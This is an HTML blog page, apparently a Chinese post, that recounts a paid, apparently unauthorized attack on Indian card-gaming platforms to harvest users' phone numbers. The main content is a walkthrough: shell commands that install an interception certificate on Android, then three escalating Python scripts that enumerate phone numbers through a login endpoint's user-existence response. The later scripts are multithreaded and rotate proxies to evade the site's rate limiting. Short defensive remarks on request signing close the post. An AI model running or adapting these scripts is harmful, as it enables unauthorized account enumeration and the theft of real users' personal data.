@@ -1,0 +1,386 @@
+<!DOCTYPE html>
+<html lang=zh>
+<head>
+    <!-- so meta -->
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="HandheldFriendly" content="True">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5" />
+    <meta name="description" content="由于这段时间失业在家，为了生计不得不接点私活。某个猎头找到我，然后简单的做了一轮面试，面试官也不懂技术，应该只是公司营销团队的。  本次目标 老板丢给我10个印度棋牌游戏站点，目标是拿下这些平台用户手机号和最近登录时间。下面是某个平台真实渗透过程，如有违法违规请联系我删除文章。 为了安全起见，我对部分敏感信息做了脱敏、截图中的敏感信息打了马赛克。下面姑且称这个倒霉平台是A 老板丢给我的A平台是一">
+<meta property="og:type" content="article">
+<meta property="og:title" content="印度棋牌游戏平台的一次渗透测试">
+<meta property="og:url" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/index.html">
+<meta property="og:site_name" content="CyberLaoZhou">
+<meta property="og:description" content="由于这段时间失业在家，为了生计不得不接点私活。某个猎头找到我，然后简单的做了一轮面试，面试官也不懂技术，应该只是公司营销团队的。  本次目标 老板丢给我10个印度棋牌游戏站点，目标是拿下这些平台用户手机号和最近登录时间。下面是某个平台真实渗透过程，如有违法违规请联系我删除文章。 为了安全起见，我对部分敏感信息做了脱敏、截图中的敏感信息打了马赛克。下面姑且称这个倒霉平台是A 老板丢给我的A平台是一">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105834016.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105851513.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105920117.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105933704.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110002364.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110024560.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110039950.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110244711.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110324863.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110630306.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110656447.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110724764.png">
+<meta property="og:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110739879.png">
+<meta property="article:published_time" content="2023-08-02T07:52:18.000Z">
+<meta property="article:modified_time" content="2025-08-02T03:08:25.089Z">
+<meta property="article:author" content="赛博老周">
+<meta property="article:tag" content="渗透测试">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105834016.png">
+    
+    
+      
+        
+          <link rel="shortcut icon" href="/images/favicon.ico">
+        
+      
+      
+        
+          <link rel="icon" type="image/png" href="/images/favicon-192x192.png" sizes="192x192">
+        
+      
+      
+        
+          <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon.png">
+        
+      
+    
+    <!-- title -->
+    <title>印度棋牌游戏平台的一次渗透测试</title>
+    <!-- async scripts -->
+    <!-- Google Analytics -->
+
+
+    <!-- Umami Analytics -->
+
+
+    <!-- styles -->
+    
+<link rel="stylesheet" href="/css/style.css">
+
+    <!-- persian styles -->
+    
+    <!-- rss -->
+    
+    
+	<!-- mathjax -->
+	
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+<body class="max-width mx-auto px3 ltr">
+    
+      <div id="header-post">
+  <a id="menu-icon" href="#" aria-label="目录"><i class="fa-solid fa-bars fa-lg"></i></a>
+  <a id="menu-icon-tablet" href="#" aria-label="目录"><i class="fa-solid fa-bars fa-lg"></i></a>
+  <a id="top-icon-tablet" href="#" aria-label="顶部" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');" style="display:none;"><i class="fa-solid fa-chevron-up fa-lg"></i></a>
+  <span id="menu">
+    <span id="nav">
+      <ul>
+        <!--
+       --><li><a href="/">首页</a></li><!--
+     --><!--
+       --><li><a href="/archives/">文章</a></li><!--
+     --><!--
+       --><li><a target="_blank" rel="noopener" href="http://github.com/probberechts">项目</a></li><!--
+     --><!--
+       --><li><a href="/tools">工具</a></li><!--
+     --><!--
+       --><li><a href="/study-guideline">学习指南</a></li><!--
+     -->
+      </ul>
+    </span>
+    <br/>
+    <span id="actions">
+      <ul>
+        
+        <li><a class="icon" aria-label="上一篇" href="/2023/09/30/earned-Bonus-via-an-vulnerability/"><i class="fa-solid fa-chevron-left" aria-hidden="true" onmouseover="$('#i-prev').toggle();" onmouseout="$('#i-prev').toggle();"></i></a></li>
+        
+        
+        <li><a class="icon" aria-label="下一篇" href="/2023/01/17/CSRF-Breakdown/"><i class="fa-solid fa-chevron-right" aria-hidden="true" onmouseover="$('#i-next').toggle();" onmouseout="$('#i-next').toggle();"></i></a></li>
+        
+        <li><a class="icon" aria-label="返回顶部" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa-solid fa-chevron-up" aria-hidden="true" onmouseover="$('#i-top').toggle();" onmouseout="$('#i-top').toggle();"></i></a></li>
+        <li><a class="icon" aria-label="分享文章" href="#"><i class="fa-solid fa-share-alt" aria-hidden="true" onmouseover="$('#i-share').toggle();" onmouseout="$('#i-share').toggle();" onclick="$('#share').toggle();return false;"></i></a></li>
+      </ul>
+      <span id="i-prev" class="info" style="display:none;">上一篇</span>
+      <span id="i-next" class="info" style="display:none;">下一篇</span>
+      <span id="i-top" class="info" style="display:none;">返回顶部</span>
+      <span id="i-share" class="info" style="display:none;">分享文章</span>
+    </span>
+    <br/>
+    <div id="share" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/"><i class="fab fa-facebook " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&text=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-twitter " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&title=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-linkedin " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&is_video=false&description=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-pinterest " aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=印度棋牌游戏平台的一次渗透测试&body=Check out this article: http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/"><i class="fa-solid fa-envelope " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&title=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-get-pocket " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&title=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-reddit " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&title=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-stumbleupon " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&title=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-digg " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&name=印度棋牌游戏平台的一次渗透测试&description="><i class="fab fa-tumblr " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://news.ycombinator.com/submitlink?u=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&t=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-hacker-news " aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+    
+    
+  </span>
+</div>
+
+    
+    <div class="content index py4 ">
+        
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+  <header>
+    
+    <h1 class="posttitle p-name" itemprop="name headline">
+        印度棋牌游戏平台的一次渗透测试
+    </h1>
+
+
+
+    <div class="meta">
+      <span class="author p-author h-card" itemprop="author" itemscope itemtype="http://schema.org/Person">
+        <span class="p-name" itemprop="name">赛博老周</span>
+      </span>
+      
+    <div class="postdate">
+      
+        <time datetime="2023-08-02T07:52:18.000Z" class="dt-published" itemprop="datePublished">2023-08-02</time>
+        
+      
+    </div>
+
+
+      
+
+      
+    <div class="article-tag">
+        <i class="fa-solid fa-tag"></i>
+        <a class="p-category" href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" rel="tag">渗透测试</a>
+    </div>
+
+
+    </div>
+  </header>
+  
+
+  <div class="content e-content" itemprop="articleBody">
+    <blockquote>
+<p>由于这段时间失业在家，为了生计不得不接点私活。某个猎头找到我，然后简单的做了一轮面试，面试官也不懂技术，应该只是公司营销团队的。</p>
+</blockquote>
+<p><strong>本次目标</strong></p>
+<p>老板丢给我10个印度棋牌游戏站点，目标是拿下这些平台用户手机号和最近登录时间。下面是某个平台真实渗透过程，如有违法违规请联系我删除文章。</p>
+<p>为了安全起见，我对部分敏感信息做了脱敏、截图中的敏感信息打了马赛克。下面姑且称这个倒霉平台是A</p>
+<p>老板丢给我的A平台是一个域名，<a target="_blank" rel="noopener" href="https://aaaa.com/">https://aaaa.com</a></p>
+<p><strong>1. web端</strong></p>
+<p>web端用的xiaocms，是一套内容管理系统，如果没有进行二次改造的话，android端的用户数据基本上不可能和该cms数据打通。不过还是针对web端做了一些尝试，得出如下结果：</p>
+<ul>
+<li>用的xiaocms，阉割了前台的留言功能，导致无法实现后台csrf操作</li>
+<li>可以暴力破解，但不知道用户名，被破解的概率很小</li>
+<li>暂时没其他思路</li>
+</ul>
+<p><strong>2. android端</strong></p>
+<p>先想办法抓数据包，安卓7.0以上版本，要抓https数据包，APP不认用户证书，只认安卓根证书，不然抓不到数据包。</p>
+<p>openssl将burp.cer转成burp.pem，然后将burp.pem改名为8位hash值,9a3b2a3e.0，然后把这个文件放到安卓系统证书目录</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">openssl x509 -inform DER -in burp.cer -out burp.pem</span><br><span class="line">openssl x509 -inform burp.pem -subject_hash_old burp.pem</span><br><span class="line">将上面证书8位hash对pem进行重命名：burp.pem &gt; 9a3b2a3e.0</span><br><span class="line">将9a3b2a3e.0推送到安卓系统证书根目录：adb push 9a3b2a3e.0 /system/etc/security/cacerts/</span><br><span class="line">adb shell chmod 644 /system/etc/security/cacerts/9a3b2a3e.0</span><br><span class="line">adb shell chgrp root /system/etc/security/cacerts/9a3b2a3e.0</span><br></pre></td></tr></table></figure>
+
+<p>重启一下安卓模拟器，设置一下代理就能抓到安卓端的数据包了</p>
+<p>老板的目的是拿用户手机号和最后一次登陆时间，冒烟走了一遍所有功能，发现没有接口有返回登陆时间。那就先想办法把手机号搞出来吧。</p>
+<p>登陆接口返回用户不存在，如果存在会返回登陆成功或者密码错误。可以利用该漏洞，把所有手机号通过撞库撞出来，印度手机号规则如下：</p>
+<p><a target="_blank" rel="noopener" href="https://en.wikipedia.org/wiki/Mobile_telephone_numbering_in_India#9xxx_series">https://en.wikipedia.org/wiki/Mobile_telephone_numbering_in_India#9xxx_series</a></p>
+<p><strong>攻击脚本v0.1</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line">url = <span class="string">&quot;https://aaaa.com/login/moblie&quot;</span></span><br><span class="line"><span class="keyword">for</span> num <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">999999</span>):    </span><br><span class="line">  num_str = <span class="string">&quot;&#123;:06d&#125;&quot;</span>.<span class="built_in">format</span>(num)    </span><br><span class="line">  mobile = <span class="string">f&quot;919840<span class="subst">&#123;num_str&#125;</span>&quot;</span>    </span><br><span class="line">  data = &#123;<span class="string">&quot;mobile&quot;</span>:mobile,<span class="string">&quot;password&quot;</span>:<span class="string">&quot;abcd123456&quot;</span>,<span class="string">&quot;ipInfo&quot;</span>:&#123;<span class="string">&quot;status&quot;</span>:<span class="string">&quot;success&quot;</span>&#125;&#125;    </span><br><span class="line">  <span class="keyword">try</span>:       </span><br><span class="line">    res = requests.post(url=url,json=data,timeout=<span class="number">5</span>)      </span><br><span class="line">    <span class="built_in">print</span>(mobile+<span class="string">&quot;,&quot;</span>+res.text)   </span><br><span class="line">  <span class="keyword">except</span>:       </span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;request failed&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<p>放在服务器上跑，防止我们SSH断开链接，脚本进程也跟着断了，所以挂到后台运行</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nohup python3 mobile_brute.py &gt; result.log 2&gt;&amp;1 &amp;</span><br></pre></td></tr></table></figure>
+
+<p>目标服务器没有WAF，没有对单个IP频繁请求做限制，所以攻击脚本v0.1基本上可以满足。目标处理高并发的能力感觉还行，一天就撞完999999次，但撞出来的结果并不理想，100万次才撞出来75条</p>
+<p>由于服务器并没有对频繁请求采取限制，串行运行太慢了，所以修改为多线程</p>
+<p><strong>攻击脚本v0.2-多线程</strong></p>
+<p>服务器CPU16核，运行10线程绰绰有余了。</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> requestsfrom concurrent.futures </span><br><span class="line"><span class="keyword">import</span> ThreadPoolExecutor</span><br><span class="line"><span class="keyword">import</span> datetime</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">brute</span>(<span class="params">start,end</span>):    </span><br><span class="line">  url = <span class="string">&quot;https://target/user/login/mobile&quot;</span>    </span><br><span class="line">  <span class="keyword">for</span> num <span class="keyword">in</span> <span class="built_in">range</span>(start,end):      </span><br><span class="line">    num_str = <span class="string">&quot;&#123;:06d&#125;&quot;</span>.<span class="built_in">format</span>(num)     </span><br><span class="line">    mobile = <span class="string">f&quot;919840<span class="subst">&#123;num_str&#125;</span>&quot;</span> </span><br><span class="line">    data = &#123;<span class="string">&quot;mobileNo&quot;</span>:mobile,<span class="string">&quot;password&quot;</span>:<span class="string">&quot;a123456&quot;</span>,<span class="string">&quot;ipInfo&quot;</span>:&#123;<span class="string">&quot;status&quot;</span>:<span class="string">&quot;success&quot;</span>&#125;&#125;      </span><br><span class="line">    <span class="keyword">try</span>:           </span><br><span class="line">      res = requests.post(url=url, json=data, proxies=proxies, timeout=<span class="number">10</span>)          </span><br><span class="line">      <span class="built_in">print</span>(mobile+<span class="string">&quot;,&quot;</span>+res.text)     </span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:        </span><br><span class="line">      <span class="built_in">print</span>(mobile+<span class="built_in">str</span>(e))</span><br><span class="line">      <span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:   </span><br><span class="line">        startime = datetime.datetime.now()   </span><br><span class="line">        num = [&#123;<span class="string">&quot;start&quot;</span>:<span class="number">1</span>,<span class="string">&quot;end&quot;</span>:<span class="number">100000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">100001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">200000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">200001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">300000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">300001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">400000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">400001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">500000</span>&#125;,            &#123;<span class="string">&quot;start&quot;</span>:<span class="number">500001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">600000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">600001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">700000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">700001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">800000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">800001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">900000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">900001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">999999</span>&#125;]   </span><br><span class="line">        <span class="keyword">with</span> ThreadPoolExecutor(max_workers=<span class="number">10</span>) <span class="keyword">as</span> executor:      </span><br><span class="line">          <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">10</span>):       </span><br><span class="line">            executor.submit(<span class="keyword">lambda</span> cxp:brute(*cxp),(num[i].get(<span class="string">&#x27;start&#x27;</span>),num[i].get(<span class="string">&#x27;end&#x27;</span>))) </span><br><span class="line">        endtime = datetime.datetime.now()   </span><br><span class="line">        <span class="built_in">print</span>(endtime-startime)</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">nohup python3 mobile_brute.py &gt; result.log 2&gt;&amp;1 &amp;</span><br></pre></td></tr></table></figure>
+
+<p>头一天晚上改好脚本开始跑，第二天早上起来一看，好多timeout</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105834016.png" alt="图片"></p>
+<p>好多success日志</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105851513.png" alt="图片"></p>
+<p>这显然有些不正常，拿了第一个success对应的手机号去APP里登录，919843558247，提示该手机号未注册。</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105920117.png" alt="图片"></p>
+<p>日志中还出现了好多 too many requests</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802105933704.png" alt="图片"></p>
+<p>显然，平台发现有人在搞他们了，做出了相应的安全对应措施了。通过测试，可以猜测应该是在业务后端或者API网关做了限流了，应该是从nginx中获取remote_addr值来限制客户端单个IP频繁发起请求。</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110002364.png" alt="图片"></p>
+<p>我设置每个请求间隔5秒</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110024560.png" alt="图片"></p>
+<p>但同样出现了429状态，Too many requests</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110039950.png" alt="图片"></p>
+<p>总不能每个请求间隔60s吧？1分钟撞一次，印度9开头的10位手机号，要撞999999999次才能撞完，一分钟一次实在不现实。</p>
+<p><strong>攻击脚本v0.3 多线程+代理IP切换</strong></p>
+<p>代理的选择：有两种不同的代理模式：residential、datacenter。</p>
+<p> residential是私人家里的用的IP，datacenter是全球各地机房的IP。两种模式都有static和rotaing模式。</p>
+<p>对于我而言，能自动切换IP是最好的，所以选择了datacenter的rotaing模式，用的share共享代理池，性价比最高。</p>
+<p>这是某个代理平台的配置界面</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110244711.png" alt="图片"></p>
+<p>后面在Access parameters里面生产一个rotating代理地址：endpoint:port</p>
+<p>先尝试下能否动态切换IP代理</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110324863.png" alt="图片"></p>
+<p>可以看到3次IP不一样的，接下来就可以改代码了</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">from</span> concurrent.futures <span class="keyword">import</span> ThreadPoolExecutorimport datetime</span><br><span class="line"><span class="keyword">def</span> <span class="title function_">brute</span>(<span class="params">start,end</span>):    </span><br><span class="line">  proxy_user = <span class="string">&quot;*********&quot;</span>    </span><br><span class="line">  proxy_pass = <span class="string">&quot;*****&quot;</span>   </span><br><span class="line">  proxies = &#123;<span class="string">&quot;http&quot;</span>: <span class="string">f&quot;http://<span class="subst">&#123;proxy_user&#125;</span>:<span class="subst">&#123;proxy_pass&#125;</span>@pr.****.com:16666&quot;</span>,            </span><br><span class="line">             <span class="string">&#x27;https&#x27;</span>: <span class="string">f&#x27;http://<span class="subst">&#123;proxy_user&#125;</span>:<span class="subst">&#123;proxy_pass&#125;</span>@pr.****.com:16666&#x27;</span>&#125;   </span><br><span class="line">  url = <span class="string">&quot;https://target.com/user/login/mobile&quot;</span>    </span><br><span class="line">  <span class="keyword">for</span> num <span class="keyword">in</span> <span class="built_in">range</span>(start,end):       </span><br><span class="line">    num_str = <span class="string">&quot;&#123;:05d&#125;&quot;</span>.<span class="built_in">format</span>(num)        </span><br><span class="line">    mobile = <span class="string">f&quot;9198450<span class="subst">&#123;num_str&#125;</span>&quot;</span>        </span><br><span class="line">    data = &#123;<span class="string">&quot;mobileNo&quot;</span>:mobile,<span class="string">&quot;password&quot;</span>:<span class="string">&quot;a123456&quot;</span>,<span class="string">&quot;ipInfo&quot;</span>:&#123;<span class="string">&quot;status&quot;</span>:<span class="string">&quot;success&quot;</span>&#125;&#125;    </span><br><span class="line">    <span class="keyword">try</span>:      </span><br><span class="line">      res = requests.post(url=url, json=data,  proxies=proxies, timeout=<span class="number">10</span>)     </span><br><span class="line">      text = mobile + <span class="string">&quot;,&quot;</span> + res.text          </span><br><span class="line">      <span class="built_in">print</span>(text)       </span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:       </span><br><span class="line">      timeout_mobile = mobile+<span class="string">&quot;,timeout&quot;</span>       </span><br><span class="line">      <span class="built_in">print</span>(timeout_mobile+<span class="string">&quot;,&quot;</span>+<span class="built_in">str</span>(e))</span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&#x27;__main__&#x27;</span>:   </span><br><span class="line">  startime = datetime.datetime.now()  </span><br><span class="line">  num = [</span><br><span class="line">    &#123;<span class="string">&quot;start&quot;</span>:<span class="number">1</span>,<span class="string">&quot;end&quot;</span>:<span class="number">10000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">10001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">20000</span>&#125;,</span><br><span class="line">    &#123;<span class="string">&quot;start&quot;</span>:<span class="number">20001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">30000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">30001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">40000</span>&#125;,</span><br><span class="line">    &#123;<span class="string">&quot;start&quot;</span>:<span class="number">40001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">50000</span>&#125;, &#123;<span class="string">&quot;start&quot;</span>:<span class="number">50001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">60000</span>&#125;,</span><br><span class="line">    &#123;<span class="string">&quot;start&quot;</span>:<span class="number">60001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">70000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">70001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">80000</span>&#125;,</span><br><span class="line">    &#123;<span class="string">&quot;start&quot;</span>:<span class="number">80001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">90000</span>&#125;,&#123;<span class="string">&quot;start&quot;</span>:<span class="number">90001</span>,<span class="string">&quot;end&quot;</span>:<span class="number">99999</span>&#125;</span><br><span class="line">  ]   </span><br><span class="line">  <span class="keyword">with</span> ThreadPoolExecutor(max_workers=<span class="number">4</span>) <span class="keyword">as</span> executor:      </span><br><span class="line">    <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">10</span>):        </span><br><span class="line">      executor.submit(<span class="keyword">lambda</span> cxp:brute(*cxp),(num[i].get(<span class="string">&#x27;start&#x27;</span>),num[i].get(<span class="string">&#x27;end&#x27;</span>)))</span><br><span class="line">    endtime = datetime.datetime.now()   </span><br><span class="line">    <span class="built_in">print</span>(endtime-startime)</span><br></pre></td></tr></table></figure>
+
+<p>印度手机号一共10位数，具体的规则上面2.2中已经贴出了维基百科了，这里简单截图说明下。其实9xxx，这3位其实没有999，有些运营商还没放出来的号段，比如下图中的空格部分，就不需要去撞库了。上面的代码示例是撞98450xxxxx后面的5位，一共撞99999次就ok了</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110630306.png" alt="图片"></p>
+<p>看下攻击脚本v0.3的效果，昨天晚上20:35左右开撞，今天14:07左右，大概撞了17.5小时，撞了139189个号码。基本上一小时撞8000号码左右，一分钟133个左右，每秒2-3次。效率还是太低，感觉脚本还可以改良，后面多线程改成协程试试看。</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110656447.png" alt="图片"></p>
+<p>先看以下v0.3跑出的结果，每跑十几、二十次就会出现无法访问目标的情况，这应该和代理有关系，后面把这些没有请求成功的手机号筛选出来再重新跑一边。</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110724764.png" alt="图片"></p>
+<p>请求失败10631次，总请求数141651，请求失败率7.5%，这么高的连接失败率挺蛋疼的，和代理的质量有很大的关系，这是无法通过自身技术来改变的事情，只能把连接失败的手机号再跑一遍了。</p>
+<p><img src="/2023/08/02/A-india-gambling-platform-hacking-experience/640-20250802110739879.png" alt="图片"></p>
+<p>最后我想说的是，攻击和防御其实最重要的是投入产出比，过度投入成本防御并不一定好，ROI可能是负的。本次案例，我觉得对方做的策略就挺好，通过判断单个IP频繁请求来限制访问业务，攻击者就需要去买代理池，甚至为了提高产出率会加机器分布式去撞成本更高了。从甲方角度来说，这里其实可以做的更加安全一些，都不需要投入过多的投入成本，只需要对每个请求进行数字签名就ok，客户端加签逻辑代码、Hmac key做混淆，就需要攻击者花大量的时间成本去反编译客户端，有些加签功能还是通过加载.so动态进行的，要找到签名逻辑和密钥更加困难了。</p>
+
+  </div>
+</article>
+
+
+
+        
+          <div id="footer-post-container">
+  <div id="footer-post">
+
+    <div id="nav-footer" style="display: none">
+      <ul>
+        
+          <li><a href="/">首页</a></li>
+        
+          <li><a href="/archives/">文章</a></li>
+        
+          <li><a target="_blank" rel="noopener" href="http://github.com/probberechts">项目</a></li>
+        
+          <li><a href="/tools">工具</a></li>
+        
+          <li><a href="/study-guideline">学习指南</a></li>
+        
+      </ul>
+    </div>
+
+    
+    
+
+    <div id="share-footer" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/"><i class="fab fa-facebook fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=http://example.com/2023/08/02/A-india-gambling-platform-hacking-experience/&text=印度棋牌游戏平台的一次渗透测试"><i class="fab fa-twitter fa-lg" aria-hidden="true"></i></a></li>
